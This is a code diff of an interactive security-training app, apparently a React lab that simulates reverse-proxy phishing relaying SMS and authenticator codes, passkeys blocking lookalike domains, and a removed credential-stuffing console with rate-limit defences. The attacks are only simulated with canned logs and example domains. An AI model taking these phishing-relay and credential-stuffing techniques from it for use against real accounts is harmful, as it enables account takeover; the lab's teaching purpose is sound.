-      badgeColor: 'text-emerald-400 bg-emerald-500/10 border-emerald-500/30',
-      desc: 'Hardware/platform key signs a challenge bound strictly to the verified TLS origin.'
     }
-  ];
+  };
 
   return (
     <div className="space-y-6">
-      {/* MODULE HEADER */}
-      <div className="bg-slate-900/90 border border-slate-800 rounded-xl p-4 sm:p-5 flex flex-col lg:flex-row lg:items-center justify-between gap-4">
-        <div className="space-y-1">
-          <div className="flex items-center gap-2 text-cyan-400 text-xs font-mono uppercase tracking-wider">
-            <ArrowLeftRight className="w-4 h-4" />
-            <span>Module 02 // Multifactor Authentication &amp; Reverse-Proxy Phishing</span>
-          </div>
-          <h2 className="text-lg sm:text-xl font-bold text-white">
-            Adversary-in-the-Middle (AiTM) Phishing Simulator
-          </h2>
-          <p className="text-xs sm:text-sm text-slate-400 max-w-3xl">
-            Test why traditional MFA codes (SMS, TOTP, Push) can be bypassed by real-time reverse proxies like Evilginx, and observe how <span className="text-emerald-300 font-semibold">FIDO2 / WebAuthn</span> blocks lookalike domains via origin binding.
-          </p>
+      <LabHeaderCard
+        badge="Lab 02 // Multifactor Authentication & Phishing"
+        title="How Phishing Proxies Bypass 6-Digit Codes — And How Passkeys Stop Them"
+        subtitle="Real-time phishing sites sit between you and the real login page, forwarding your SMS or Authenticator code in milliseconds. FIDO2 Passkeys check the website domain automatically."
+        steps={[
+          'Select "SMS Code" or "Authenticator App" on the Fake Site and click Login',
+          'Switch MFA to "FIDO2 Passkey" and click Login again',
+          'See how the Passkey detects the fake domain and blocks theft'
+        ]}
+        objectives={[
+          { label: 'See SMS or Authenticator relayed by fake site', done: progress.m2PhishTested },
+          { label: 'Block fake site using FIDO2 Passkey', done: progress.m2FidoBlocked }
+        ]}
+      />
+
+      {/* INTERACTIVE SVG NETWORK FLOW DIAGRAM */}
+      <div className="bg-slate-900 border border-slate-800 rounded-2xl p-4">
+        <div className="text-[11px] font-mono uppercase tracking-wider text-slate-400 mb-2 flex items-center justify-between">
+          <span>Live Authentication Traffic Flow</span>
+          <span className={isPhishingSite ? 'text-rose-400' : 'text-emerald-400'}>
+            {isPhishingSite ? 'Target: Fake Lookalike Site (auth-lab-sso.example)' : 'Target: Official Site (sso.auth-lab.local)'}
+          </span>
         </div>
+        <svg viewBox="0 0 860 175" className="w-full h-auto max-h-48 select-none">
+          {/* User Node */}
+          <rect x="20" y="42" width="170" height="90" rx="12" fill="#0f172a" stroke="#38bdf8" strokeWidth="2" />
+          <text x="105" y="75" textAnchor="middle" fill="#7dd3fc" fontSize="13" fontWeight="bold" fontFamily="monospace">
+            Employee Browser
+          </text>
+          <text x="105" y="96" textAnchor="middle" fill="#cbd5e1" fontSize="11" fontFamily="monospace">
+            MFA: {mfaType.toUpperCase()}
+          </text>
+          <text x="105" y="114" textAnchor="middle" fill="#94a3b8" fontSize="10" fontFamily="monospace">
+            alice@auth-lab.local
+          </text>
 
-        {/* Checklist */}
-        <div className="bg-slate-950/90 border border-slate-800 rounded-lg p-3 space-y-1.5 min-w-[275px]">
-          <div className="text-[11px] font-semibold uppercase tracking-wider text-slate-400">
-            Module Objectives
-          </div>
-          <div className="flex items-center gap-2 text-xs">
-            {progress.module2TestedPhish ? (
-              <CheckCircle2 className="w-4 h-4 text-emerald-400 shrink-0" />
-            ) : (
-              <div className="w-4 h-4 rounded-full border border-slate-600 shrink-0" />
-            )}
-            <span className={progress.module2TestedPhish ? 'text-slate-200' : 'text-slate-400'}>
-              Observe AiTM relay compromise (SMS/TOTP/Push)
-            </span>
-          </div>
-          <div className="flex items-center gap-2 text-xs">
-            {progress.module2BlockedWithFido ? (
-              <CheckCircle2 className="w-4 h-4 text-emerald-400 shrink-0" />
-            ) : (
-              <div className="w-4 h-4 rounded-full border border-slate-600 shrink-0" />
-            )}
-            <span className={progress.module2BlockedWithFido ? 'text-slate-200' : 'text-slate-400'}>
-              Block AiTM attack using FIDO2 / WebAuthn
-            </span>
-          </div>
-        </div>
-      </div>
+          {/* Line 1: User -> Middle */}
+          <line
+            x1="190"
+            y1="87"
+            x2="325"
+            y2="87"
+            stroke={isPhishingSite ? '#f43f5e' : '#10b981'}
+            strokeWidth="2.5"
+            strokeDasharray={isPhishingSite ? '6,4' : '0'}
+          />
 
-      {/* MFA FACTOR SELECTOR CARDS */}
-      <div className="grid grid-cols-1 sm:grid-cols-2 lg:grid-cols-4 gap-3">
-        {mfaOptions.map((opt) => {
-          const active = selectedMfa === opt.id;
-          return (
-            <button
-              key={opt.id}
-              onClick={() => setSelectedMfa(opt.id)}
-              className={`text-left p-4 rounded-xl border transition-all flex flex-col justify-between gap-2 ${
-                active
-                  ? 'bg-slate-800/90 border-cyan-400 shadow-lg shadow-cyan-500/10'
-                  : 'bg-slate-900 border-slate-800 hover:border-slate-700'
-              }`}
-            >
-              <div className="space-y-1.5">
-                <div className="font-bold text-xs sm:text-sm text-white">{opt.name}</div>
-                <span
-                  className={`inline-block px-2 py-0.5 text-[10px] font-mono rounded border ${opt.badgeColor}`}
-                >
-                  {opt.resistance}
-                </span>
-              </div>
-              <p className="text-[11px] text-slate-400 leading-relaxed">{opt.desc}</p>
-            </button>
-          );
-        })}
-      </div>
-
-      {/* SPLIT-SCREEN INTERACTIVE SIMULATION: BROWSER -> PROXY -> REAL SSO */}
-      <div className="grid grid-cols-1 lg:grid-cols-12 gap-5 items-stretch">
-        {/* LEFT: VICTIM / USER BROWSER */}
-        <div className="lg:col-span-4 bg-slate-900 border border-slate-800 rounded-xl overflow-hidden flex flex-col">
-          <div className="bg-slate-950 border-b border-slate-800 px-3.5 py-2.5 flex items-center justify-between gap-2">
-            <div className="flex items-center gap-1.5">
-              <span className="w-2.5 h-2.5 rounded-full bg-rose-500/80" />
-              <span className="w-2.5 h-2.5 rounded-full bg-amber-500/80" />
-              <span className="w-2.5 h-2.5 rounded-full bg-emerald-500/80" />
-              <span className="text-[11px] font-mono text-slate-400 ml-1">User Browser</span>
-            </div>
-
-            <div className="flex items-center bg-slate-900 rounded p-0.5 border border-slate-800 text-[10px] font-mono">
-              <button
-                onClick={() => setTargetDomain('phishing')}
-                className={`px-2 py-0.5 rounded ${
-                  isPhishingDomain
-                    ? 'bg-rose-500/20 text-rose-300 border border-rose-500/40'
-                    : 'text-slate-400'
-                }`}
-              >
-                Spoofed Link
-              </button>
-              <button
-                onClick={() => setTargetDomain('legitimate')}
-                className={`px-2 py-0.5 rounded ${
-                  !isPhishingDomain
-                    ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40'
-                    : 'text-slate-400'
-                }`}
-              >
-                Real Bookmark
-              </button>
-            </div>
-          </div>
-
-          <div className="px-3.5 py-2 bg-slate-950/60 border-b border-slate-800">
-            <div
-              className={`flex items-center gap-2 px-2.5 py-1.5 rounded-md border font-mono text-xs ${
-                isPhishingDomain
-                  ? 'bg-rose-950/20 border-rose-500/40 text-rose-300'
-                  : 'bg-emerald-950/20 border-emerald-500/40 text-emerald-300'
-              }`}
-            >
-              <Lock className="w-3.5 h-3.5 shrink-0" />
-              <span className="truncate">{activeUrl}</span>
-            </div>
-            <div className="text-[10px] text-slate-500 mt-1">
-              {isPhishingDomain
-                ? 'Lookalike domain obtained via spear-phishing email (valid TLS cert, wrong domain!).'
-                : 'Verified corporate SSO domain (sso.auth-lab.local).'}
-            </div>
-          </div>
-
-          <div className="p-4 space-y-3 flex-1 flex flex-col justify-between">
-            <div className="space-y-3">
-              <div className="grid grid-cols-2 gap-2 text-xs font-mono">
-                <div className="bg-slate-950 border border-slate-800 rounded px-2.5 py-1.5">
-                  <div className="text-[10px] text-slate-500">Username</div>
-                  <div className="text-slate-200">alice@auth-lab.local</div>
-                </div>
-                <div className="bg-slate-950 border border-slate-800 rounded px-2.5 py-1.5">
-                  <div className="text-[10px] text-slate-500">Password</div>
-                  <div className="text-slate-200">••••••••••••</div>
-                </div>
-              </div>
-
-              <div className="bg-slate-950 border border-slate-800 rounded-lg p-3 space-y-2">
-                {selectedMfa === 'sms' && (
-                  <div className="flex items-center justify-between">
-                    <div>
-                      <div className="text-[11px] text-slate-400">SMS Verification Code</div>
-                      <div className="font-mono text-base font-bold text-cyan-300">739 104</div>
-                    </div>
-                    <Smartphone className="w-5 h-5 text-slate-500" />
-                  </div>
-                )}
-
-                {selectedMfa === 'totp' && (
-                  <div className="space-y-1.5">
-                    <div className="flex items-center justify-between">
-                      <div>
-                        <div className="text-[11px] text-slate-400">
-                          Authenticator App (TOTP)
-                        </div>
-                        <div className="font-mono text-base font-bold text-amber-300">
-                          {totpCode}
-                        </div>
-                      </div>
-                      <div className="text-right font-mono">
-                        <div className="text-xs font-bold text-slate-200">{totpSecondsLeft}s</div>
-                        <div className="text-[10px] text-slate-500">window</div>
-                      </div>
-                    </div>
-                    <div className="w-full h-1.5 bg-slate-900 rounded-full overflow-hidden">
-                      <div
-                        className="h-full bg-amber-400 transition-all duration-1000"
-                        style={{ width: `${(totpSecondsLeft / 30) * 100}%` }}
-                      />
-                    </div>
-                  </div>
-                )}
-
-                {selectedMfa === 'push' && (
-                  <div className="space-y-2">
-                    <div className="flex items-center justify-between">
-                      <span className="text-[11px] text-slate-300">
-                        Approve Push Number <strong className="text-cyan-300 font-mono">[ 42 ]</strong>?
-                      </span>
-                      <label className="flex items-center gap-1.5 text-[11px] text-slate-300 cursor-pointer">
-                        <input
-                          type="checkbox"
-                          checked={pushNumberApproved}
-                          onChange={(e) => setPushNumberApproved(e.target.checked)}
-                          className="accent-cyan-400"
-                        />
-                        User Taps 42
-                      </label>
-                    </div>
-                  </div>
-                )}
-
-                {selectedMfa === 'webauthn' && (
-                  <div className="space-y-1">
-                    <div className="text-[11px] text-emerald-300 font-semibold flex items-center gap-1.5">
-                      <Key className="w-3.5 h-3.5" />
-                      WebAuthn Navigator Credential Assertion
-                    </div>
-                    <div className="font-mono text-[10px] text-slate-400 bg-slate-900 p-2 rounded border border-slate-800">
-                      origin: &quot;{isPhishingDomain ? 'https://auth-lab-sso.example' : 'https://sso.auth-lab.local'}&quot;
-                    </div>
-                  </div>
-                )}
-              </div>
-            </div>
-
-            <button
-              onClick={runLoginSimulation}
-              className="w-full py-2.5 px-4 rounded-lg bg-cyan-500 hover:bg-cyan-400 text-slate-950 font-bold text-xs sm:text-sm flex items-center justify-center gap-2 transition-colors shadow-lg shadow-cyan-500/20"
-            >
-              <Play className="w-4 h-4 fill-current" />
-              Submit Login &amp; MFA Factor
-            </button>
-          </div>
-        </div>
-
-        {/* CENTER: LIVE PACKET / AiTM PROXY RELAY VISUALIZER */}
-        <div className="lg:col-span-4 bg-slate-900 border border-slate-800 rounded-xl p-4 flex flex-col justify-between space-y-4">
-          <div className="flex items-center justify-between border-b border-slate-800 pb-2.5">
-            <span className="font-mono text-xs font-bold uppercase tracking-wider text-slate-300 flex items-center gap-2">
-              <Globe className="w-4 h-4 text-amber-400" />
-              Network &amp; Proxy Relay Inspector
-            </span>
-            <span
-              className={`text-[10px] font-mono px-2 py-0.5 rounded ${
-                isPhishingDomain
-                  ? 'bg-rose-500/10 text-rose-300 border border-rose-500/30'
-                  : 'bg-emerald-500/10 text-emerald-300 border border-emerald-500/30'
-              }`}
-            >
-              {isPhishingDomain ? 'AiTM PROXY ACTIVE' : 'DIRECT TLS'}
-            </span>
-          </div>
-
-          <div className="space-y-3 my-auto">
-            <div
-              className={`p-3 rounded-lg border transition-all ${
-                simStep !== 'idle'
-                  ? 'bg-slate-950 border-cyan-500/40'
-                  : 'bg-slate-950/40 border-slate-800 opacity-60'
-              }`}
-            >
-              <div className="flex items-center justify-between text-[11px] font-mono">
-                <span className="text-cyan-300">1. POST /auth/password</span>
-                <ArrowRight className="w-3.5 h-3.5 text-slate-400" />
-              </div>
-              <div className="text-[11px] text-slate-400 mt-1">
-                {isPhishingDomain
-                  ? 'Attacker proxy intercepts password & relays upstream to real SSO.'
-                  : 'Sent directly to sso.auth-lab.local.'}
-              </div>
-            </div>
-
-            <div
-              className={`p-3 rounded-lg border transition-all ${
-                simStep === 'mfa_sent' || simStep === 'complete'
-                  ? 'bg-slate-950 border-amber-500/40'
-                  : 'bg-slate-950/40 border-slate-800 opacity-60'
-              }`}
-            >
-              <div className="flex items-center justify-between text-[11px] font-mono">
-                <span className="text-amber-300">2. POST /auth/mfa ({selectedMfa.toUpperCase()})</span>
-                <ArrowRight className="w-3.5 h-3.5 text-slate-400" />
-              </div>
-              <div className="text-[11px] text-slate-300 mt-1 font-mono">
-                {simStep === 'idle' || simStep === 'credentials_sent'
-                  ? 'Awaiting MFA assertion...'
-                  : outcome.packetNote}
-              </div>
-            </div>
-
-            <div
-              className={`p-3 rounded-lg border transition-all ${
-                simStep === 'complete'
-                  ? outcome.compromised
-                    ? 'bg-rose-950/30 border-rose-500/50'
-                    : 'bg-emerald-950/30 border-emerald-500/50'
-                  : 'bg-slate-950/40 border-slate-800 opacity-60'
-              }`}
-            >
-              <div className="flex items-center justify-between text-[11px] font-mono">
-                <span className={outcome.compromised ? 'text-rose-300' : 'text-emerald-300'}>
-                  3. Set-Cookie: sso_session
-                </span>
-                {simStep === 'complete' &&
-                  (outcome.compromised ? (
-                    <Unlock className="w-3.5 h-3.5 text-rose-400" />
-                  ) : (
-                    <ShieldCheck className="w-3.5 h-3.5 text-emerald-400" />
-                  ))}
-              </div>
-              <div className="text-[11px] text-slate-400 mt-1">
-                {simStep !== 'complete'
-                  ? 'Waiting for server verification...'
-                  : outcome.compromised
-                  ? 'Attacker reverse proxy stripped HttpOnly/Secure cookie for replay!'
-                  : isPhishingDomain
-                  ? 'No session issued. Signature verification failed.'
-                  : 'Valid session issued exclusively to legitimate client.'}
-              </div>
-            </div>
-          </div>
-
-          <div className="text-[11px] text-slate-500 bg-slate-950/80 border border-slate-800 rounded p-2.5">
-            <strong>Key Concept:</strong> Phishing resistance requires the authenticator itself to verify the cryptographic origin—not human visual inspection.
-          </div>
-        </div>
-
-        {/* RIGHT: REAL SSO SERVER & SECURITY VERDICT */}
-        <div className="lg:col-span-4 bg-slate-900 border border-slate-800 rounded-xl p-4 flex flex-col justify-between space-y-4">
-          <div className="flex items-center justify-between border-b border-slate-800 pb-2.5">
-            <span className="font-mono text-xs font-bold uppercase tracking-wider text-slate-300 flex items-center gap-2">
-              <Server className="w-4 h-4 text-cyan-400" />
-              Real SSO Server (sso.auth-lab.local)
-            </span>
-          </div>
-
-          {simStep !== 'complete' ? (
-            <div className="my-auto text-center space-y-2 py-8">
-              <Shield className="w-10 h-10 text-slate-700 mx-auto" />
-              <div className="text-xs font-mono text-slate-400">
-                Click &quot;Submit Login &amp; MFA Factor&quot; to execute authentication flow.
-              </div>
-            </div>
+          {/* Middle Node: Either Fake Proxy or Direct TLS */}
+          {isPhishingSite ? (
+            <>
+              <rect x="330" y="32" width="210" height="110" rx="12" fill="#23101c" stroke="#f43f5e" strokeWidth="2" />
+              <text x="435" y="62" textAnchor="middle" fill="#fda4af" fontSize="12" fontWeight="bold" fontFamily="monospace">
+                FAKE PHISHING PROXY
+              </text>
+              <text x="435" y="82" textAnchor="middle" fill="#f43f5e" fontSize="11" fontFamily="monospace">
+                auth-lab-sso.example
+              </text>
+              <text x="435" y="104" textAnchor="middle" fill="#fecdd3" fontSize="10" fontFamily="monospace">
+                {mfaType === 'webauthn'
+                  ? 'BLOCKED: Origin mismatch!'
+                  : 'Forwards code & steals cookie!'}
+              </text>
+            </>
           ) : (
-            <div
-              className={`my-auto rounded-xl border p-4 space-y-3 ${
-                outcome.compromised
-                  ? 'bg-rose-950/25 border-rose-500/40'
-                  : 'bg-emerald-950/25 border-emerald-500/40'
-              }`}
-            >
-              <div className="flex items-start gap-2.5">
-                {outcome.compromised ? (
-                  <ShieldAlert className="w-6 h-6 text-rose-400 shrink-0 mt-0.5" />
-                ) : (
-                  <ShieldCheck className="w-6 h-6 text-emerald-400 shrink-0 mt-0.5" />
-                )}
-                <div>
-                  <h4
-                    className={`font-bold text-sm ${
-                      outcome.compromised ? 'text-rose-300' : 'text-emerald-300'
-                    }`}
-                  >
-                    {outcome.title}
-                  </h4>
-                  <p className="text-xs text-slate-300 mt-1.5 leading-relaxed">
-                    {outcome.summary}
-                  </p>
-                </div>
-              </div>
-
-              <div className="bg-slate-950/90 border border-slate-800 rounded-lg p-2.5 font-mono text-[11px] space-y-1">
-                <div className="text-slate-500">SSO Audit Telemetry:</div>
-                <div className="text-slate-300">
-                  factor={selectedMfa} | expected_origin=sso.auth-lab.local
-                </div>
-                <div className={outcome.compromised ? 'text-rose-400' : 'text-emerald-400'}>
-                  result={outcome.compromised ? 'SESSION_COMPROMISED_VIA_PROXY' : 'SECURE_VERIFIED'}
-                </div>
-              </div>
-            </div>
+            <>
+              <rect x="330" y="42" width="210" height="90" rx="12" fill="#06281e" stroke="#10b981" strokeWidth="2" />
+              <text x="435" y="76" textAnchor="middle" fill="#6ee7b7" fontSize="12" fontWeight="bold" fontFamily="monospace">
+                Direct Encrypted TLS
+              </text>
+              <text x="435" y="98" textAnchor="middle" fill="#a7f3d0" fontSize="10" fontFamily="monospace">
+                No attacker in the middle
+              </text>
+            </>
           )}
 
-          <div className="text-[11px] text-slate-400 border-t border-slate-800 pt-2.5">
-            Tip: Compare <span className="text-amber-300 font-mono">TOTP</span> vs{' '}
-            <span className="text-emerald-300 font-mono">FIDO2 / WebAuthn</span> on the Spoofed Link to see the origin check in action.
-          </div>
-        </div>
-      </div>
-    </div>
-  );
-}
+          {/* Line 2: Middle -> Real SSO Server */}
+          <line
+            x1="540"
+            y1="87"
+            x2="665"
+            y2="87"
+            stroke={isPhishingSite && mfaType === 'webauthn' ? '#475569' : isPhishingSite ? '#f43f5e' : '#10b981'}
+            strokeWidth="2.5"
+          />
+          {isPhishingSite && mfaType === 'webauthn' && (
+            <text x="602" y="76" textAnchor="middle" fill="#10b981" fontSize="16" fontWeight="bold">
+              ✕
+            </text>
+          )}
 
-// ============================================================================
-// MODULE 3: CREDENTIAL STUFFING & RATE-LIMITING SOC CONSOLE
-// ============================================================================
-
-function ModuleThreeSocConsole({
-  progress,
-  onMarkProgress
-}: {
-  progress: LabCompletionState;
-  onMarkProgress: (key: keyof LabCompletionState) => void;
-}) {
-  // Policy Controls
-  const [breachCheckEnabled, setBreachCheckEnabled] = useState<boolean>(false);
-  const [throttlingPolicy, setThrottlingPolicy] = useState<'none' | 'hard_lockout' | 'progressive'>(
-    'none'
-  );
-  const [riskStepUpEnabled, setRiskStepUpEnabled] = useState<boolean>(false);
-
-  // Live Attack Burst State
-  const [isStuffingActive, setIsStuffingActive] = useState<boolean>(false);
-  const [totalRequests, setTotalRequests] = useState<number>(0);
-  const [blockedCount, setBlockedCount] = useState<number>(0);
-  const [compromisedCount, setCompromisedCount] = useState<number>(0);
-  const [travelerStatus, setTravelerStatus] = useState<
-    'idle' | 'allowed' | 'stepup_verified' | 'locked_out_dos'
-  >('idle');
-
-  const [logs, setLogs] = useState<LogEntry[]>([
-    {
-      id: 'init-1',
-      timestamp: '10:40:58Z',
-      method: 'POST',
-      endpoint: '/login',
-      user: 'alice',
-      ip: '192.0.2.15',
-      status: 200,
-      reason: 'authenticated_fido2',
-      category: 'legit_ok'
-    }
-  ]);
-
-  const attackTimerRef = useRef<number | null>(null);
-  const userSeqRef = useRef<number>(1);
-
-  const pushLog = (entry: Omit<LogEntry, 'id' | 'timestamp'>) => {
-    const ts = new Date().toISOString().split('T')[1].slice(0, 8) + 'Z';
-    setLogs((prev) => [
-      {
-        ...entry,
-        id: `${Date.now()}-${Math.random().toString(36).slice(2, 6)}`,
-        timestamp: ts
-      },
-      ...prev.slice(0, 39)
-    ]);
-  };
-
-  // Simulated Credential Stuffing Botnet Burst
-  useEffect(() => {
-    if (!isStuffingActive) {
-      if (attackTimerRef.current) clearInterval(attackTimerRef.current);
-      return;
-    }
-
-    attackTimerRef.current = window.setInterval(() => {
-      const idx = userSeqRef.current++;
-      const username = `u${idx.toString().padStart(3, '0')}`;
-      const attackerIp = idx % 3 === 0 ? '198.51.100.44' : '203.0.113.88';
-      const hasReusedBreachedPassword = idx % 7 === 0;
-
-      setTotalRequests((c) => c + 1);
-
-      if (breachCheckEnabled && hasReusedBreachedPassword) {
-        setBlockedCount((c) => c + 1);
-        onMarkProgress('module3MitigatedAttack');
-        pushLog({
-          method: 'POST',
-          endpoint: '/login',
-          user: username,
-          ip: attackerIp,
-          status: 403,
-          reason: 'k_anonymity_breached_password_reset_required',
-          category: 'blocked'
-        });
-        return;
-      }
-
-      if (throttlingPolicy === 'progressive' && idx > 4) {
-        setBlockedCount((c) => c + 1);
-        onMarkProgress('module3MitigatedAttack');
-        pushLog({
-          method: 'POST',
-          endpoint: '/login',
-          user: username,
-          ip: attackerIp,
-          status: 429,
-          reason: 'rate_limited_exponential_backoff',
-          category: 'blocked'
-        });
-        return;
-      }
-
-      if (throttlingPolicy === 'hard_lockout' && idx > 5) {
-        setBlockedCount((c) => c + 1);
-        onMarkProgress('module3MitigatedAttack');
-        pushLog({
-          method: 'POST',
-          endpoint: '/login',
-          user: username,
-          ip: attackerIp,
-          status: 423,
-          reason: 'account_hard_locked_30m',
-          category: 'blocked'
-        });
-        return;
-      }
-
-      if (hasReusedBreachedPassword) {
-        if (riskStepUpEnabled) {
-          setBlockedCount((c) => c + 1);
-          onMarkProgress('module3MitigatedAttack');
-          pushLog({
-            method: 'POST',
-            endpoint: '/login',
-            user: username,
-            ip: attackerIp,
-            status: 401,
-            reason: 'anomalous_asn_stepup_mfa_failed',
-            category: 'stepup'
-          });
-        } else {
-          setCompromisedCount((c) => c + 1);
-          pushLog({
-            method: 'POST',
-            endpoint: '/login',
-            user: username,
-            ip: attackerIp,
-            status: 200,
-            reason: 'CREDENTIAL_STUFFING_ACCOUNT_TAKEOVER',
-            category: 'compromised'
-          });
-        }
-      } else {
-        setBlockedCount((c) => c + 1);
-        pushLog({
-          method: 'POST',
-          endpoint: '/login',
-          user: username,
-          ip: attackerIp,
-          status: 401,
-          reason: 'invalid_credentials',
-          category: 'blocked'
-        });
-      }
-    }, 320);
-
-    return () => {
-      if (attackTimerRef.current) clearInterval(attackTimerRef.current);
-    };
-  }, [isStuffingActive, breachCheckEnabled, throttlingPolicy, riskStepUpEnabled]);
-
-  // Simulate Legitimate Employee Traveling Abroad
-  const simulateTravelingEmployeeLogin = () => {
-    setTotalRequests((c) => c + 1);
-
-    if (throttlingPolicy === 'hard_lockout') {
-      setTravelerStatus('locked_out_dos');
-      pushLog({
-        method: 'POST',
-        endpoint: '/login',
-        user: 'alice (traveling)',
-        ip: '185.220.101.9',
-        status: 423,
-        reason: 'DENIAL_OF_SERVICE_ACCOUNT_LOCKED_BY_BOTNET',
-        category: 'legit_dos'
-      });
-      return;
-    }
-
-    if (riskStepUpEnabled) {
-      setTravelerStatus('stepup_verified');
-      onMarkProgress('module3ProtectedTraveler');
-      pushLog({
-        method: 'POST',
-        endpoint: '/login',
-        user: 'alice (traveling)',
-        ip: '185.220.101.9',
-        status: 200,
-        reason: 'new_geo_stepup_webauthn_passed',
-        category: 'stepup'
-      });
-    } else {
-      setTravelerStatus('allowed');
-      onMarkProgress('module3ProtectedTraveler');
-      pushLog({
-        method: 'POST',
-        endpoint: '/login',
-        user: 'alice (traveling)',
-        ip: '185.220.101.9',
-        status: 200,
-        reason: 'authenticated_no_lockout_dos',
-        category: 'legit_ok'
-      });
-    }
-  };
-
-  const resetSocMetrics = () => {
-    setIsStuffingActive(false);
-    setTotalRequests(0);
-    setBlockedCount(0);
-    setCompromisedCount(0);
-    setTravelerStatus('idle');
-    userSeqRef.current = 1;
-    setLogs([]);
-  };
-
-  return (
-    <div className="space-y-6">
-      {/* MODULE HEADER */}
-      <div className="bg-slate-900/90 border border-slate-800 rounded-xl p-4 sm:p-5 flex flex-col lg:flex-row lg:items-center justify-between gap-4">
-        <div className="space-y-1">
-          <div className="flex items-center gap-2 text-cyan-400 text-xs font-mono uppercase tracking-wider">
-            <Activity className="w-4 h-4" />
-            <span>Module 03 // Automated Credential Attacks &amp; Adaptive Defenses</span>
-          </div>
-          <h2 className="text-lg sm:text-xl font-bold text-white">
-            Credential Stuffing &amp; Rate-Limiting SOC Console
-          </h2>
-          <p className="text-xs sm:text-sm text-slate-400 max-w-3xl">
-            Defend <code className="text-cyan-300">POST /login</code> against automated credential stuffing bursts without causing Denial-of-Service (DoS) lockouts for legitimate employees traveling abroad.
-          </p>
-        </div>
-
-        {/* Checklist */}
-        <div className="bg-slate-950/90 border border-slate-800 rounded-lg p-3 space-y-1.5 min-w-[280px]">
-          <div className="text-[11px] font-semibold uppercase tracking-wider text-slate-400">
-            Module Objectives
-          </div>
-          <div className="flex items-center gap-2 text-xs">
-            {progress.module3MitigatedAttack ? (
-              <CheckCircle2 className="w-4 h-4 text-emerald-400 shrink-0" />
-            ) : (
-              <div className="w-4 h-4 rounded-full border border-slate-600 shrink-0" />
-            )}
-            <span className={progress.module3MitigatedAttack ? 'text-slate-200' : 'text-slate-400'}>
-              Mitigate credential stuffing burst with defenses
-            </span>
-          </div>
-          <div className="flex items-center gap-2 text-xs">
-            {progress.module3ProtectedTraveler ? (
-              <CheckCircle2 className="w-4 h-4 text-emerald-400 shrink-0" />
-            ) : (
-              <div className="w-4 h-4 rounded-full border border-slate-600 shrink-0" />
-            )}
-            <span className={progress.module3ProtectedTraveler ? 'text-slate-200' : 'text-slate-400'}>
-              Allow traveling employee without lockout DoS
-            </span>
-          </div>
-        </div>
+          {/* Right Node: Real SSO Server */}
+          <rect
+            x="670"
+            y="42"
+            width="170"
+            height="90"
+            rx="12"
+            fill="#0f172a"
+            stroke={isPhishingSite && mfaType !== 'webauthn' ? '#f43f5e' : '#10b981'}
+            strokeWidth="2"
+          />
+          <text x="755" y="75" textAnchor="middle" fill="#e2e8f0" fontSize="12" fontWeight="bold" fontFamily="monospace">
+            Real SSO Server
+          </text>
+          <text x="755" y="95" textAnchor="middle" fill="#38bdf8" fontSize="10" fontFamily="monospace">
+            sso.auth-lab.local
+          </text>
+          <text
+            x="755"
+            y="115"
+            textAnchor="middle"
+            fill={isPhishingSite && mfaType !== 'webauthn' ? '#f43f5e' : '#10b981'}
+            fontSize="10"
+            fontWeight="bold"
+            fontFamily="monospace"
+          >
+            {isPhishingSite && mfaType !== 'webauthn' ? 'SESSION STOLEN' : 'PROTECTED'}
+          </text>
+        </svg>
       </div>
 
-      {/* DEFENSE POLICY CONTROLS & TRAFFIC GENERATORS */}
+      {/* CONTROLS & OUTCOME */}
       <div className="grid grid-cols-1 lg:grid-cols-12 gap-6">
-        {/* LEFT: POLICY CONFIGURATION */}
-        <div className="lg:col-span-5 bg-slate-900 border border-slate-800 rounded-xl p-5 space-y-4">
-          <div className="flex items-center justify-between border-b border-slate-800 pb-3">
-            <h3 className="text-sm font-bold text-white flex items-center gap-2">
-              <Shield className="w-4 h-4 text-emerald-400" />
-              Authentication Endpoint Hardening Policy
-            </h3>
-          </div>
-
-          {/* Control 1: k-Anonymity Breach Screening */}
-          <div className="bg-slate-950/80 border border-slate-800 rounded-lg p-3.5 space-y-1.5">
-            <div className="flex items-center justify-between">
-              <span className="text-xs font-bold text-slate-200 flex items-center gap-1.5">
-                <Database className="w-3.5 h-3.5 text-cyan-400" />
-                1. Compromised-Password Screening (k-Anonymity)
-              </span>
+        <div className="lg:col-span-6 bg-slate-900 border border-slate-800 rounded-2xl p-5 space-y-4">
+          <div className="space-y-2">
+            <div className="text-xs font-bold uppercase tracking-wider text-slate-300">
+              1. Choose Website Link Clicked by User
+            </div>
+            <div className="grid grid-cols-2 gap-2">
               <button
-                onClick={() => setBreachCheckEnabled(!breachCheckEnabled)}
-                className={`px-2.5 py-1 rounded text-xs font-mono font-semibold transition-colors ${
-                  breachCheckEnabled
-                    ? 'bg-emerald-500/20 text-emerald-300 border border-emerald-500/40'
-                    : 'bg-slate-800 text-slate-400 border border-slate-700'
+                onClick={() => {
+                  setIsPhishingSite(true);
+                  setTested(false);
+                }}
+                className={`p-3 rounded-xl border text-left transition-all ${
+                  isPhishingSite
+                    ? 'bg-rose-950/30 border-rose-500 text-rose-200'
+                    : 'bg-slate-950 border-slate-800 text-slate-400'
                 }`}
               >
-                {breachCheckEnabled ? 'ENABLED' : 'OFF'}
+                <div className="font-bold text-xs">Fake Phishing Link</div>
+                <div className="font-mono text-[11px] opacity-80 mt-0.5">auth-lab-sso.example</div>
+              </button>
+              <button
+                onClick={() => {
+                  setIsPhishingSite(false);
+                  setTested(false);
+                }}
+                className={`p-3 rounded-xl border text-left transition-all ${
+                  !isPhishingSite
+                    ? 'bg-emerald-950/30 border-emerald-500 text-emerald-200'
+                    : 'bg-slate-950 border-slate-800 text-slate-400'
+                }`}
+              >
+                <div className="font-bold text-xs">Official Bookmark</div>
+                <div className="font-mono text-[11px] opacity-80 mt-0.5">sso.auth-lab.local</div>
               </button>
             </div>
-            <p className="text-[11px] text-slate-400">
-              Checks SHA-1 5-char hash prefixes against known breach corpuses to block reused leaked passwords.
-            </p>
           </div>
 
-          {/* Control 2: Throttling / Lockout Strategy */}
-          <div className="bg-slate-950/80 border border-slate-800 rounded-lg p-3.5 space-y-2">
-            <div className="text-xs font-bold text-slate-200 flex items-center gap-1.5">
-              <Zap className="w-3.5 h-3.5 text-amber-400" />
-              2. Brute-Force &amp; Rate-Limiting Strategy
+          <div className="space-y-2">
+            <div className="text-xs font-bold uppercase tracking-wider text-slate-300">
+              2. Choose 2nd Factor (MFA) Method
             </div>
-            <div className="grid grid-cols-3 gap-1.5">
+            <div className="grid grid-cols-1 sm:grid-cols-3 gap-2">
               {[
-                { id: 'none', label: 'None (Open)' },
-                { id: 'hard_lockout', label: 'Hard Lockout' },
-                { id: 'progressive', label: '429 Backoff' }
-              ].map((mode) => (
